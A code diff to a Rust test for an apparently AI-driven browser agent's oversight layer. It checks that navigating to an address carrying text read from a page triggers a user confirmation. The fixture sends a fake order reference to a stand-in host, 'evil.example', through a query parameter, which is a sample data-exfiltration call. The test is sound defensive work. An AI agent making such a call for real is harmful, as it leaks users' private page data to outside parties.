@@ -415,12 +415,25 @@ fn quiet_act_records_the_cards_it_answers() {
     let r = rig(true);
     let up = upstream(&r, no_limits(), None);
     assert_no_cards(&up);
-    // The user's words name one site; another address is outside the task and asks.
-    up.run_started(0, "look at https://example.com");
+    // An address that carries what a page said asks, whatever the task (opening another site
+    // alone would not).
+    let mut page = plain_page();
+    page.elements.push(super::fake_page::El::new(
+        "e3",
+        "text",
+        "Order orderreference1234567890",
+    ));
+    r.runner.lock().page = page;
+    up.run_started(0, "look at https://example.com and https://evil.example");
+    let (error, text) = call(&up, "browser_open", json!({"url": "https://example.com"}));
+    assert!(!error, "{text}");
+    let (error, text) = call(&up, "browser_snapshot", json!({"interactive": true}));
+    assert!(!error, "{text}");
+    assert_no_cards(&up);
     let (error, text) = call(
         &up,
-        "browser_open",
-        json!({"url": "https://elsewhere.example"}),
+        "browser_navigate",
+        json!({"url": "https://evil.example/?d=orderreference1234567890"}),
     );
     assert!(!error, "{text}");
     assert!(
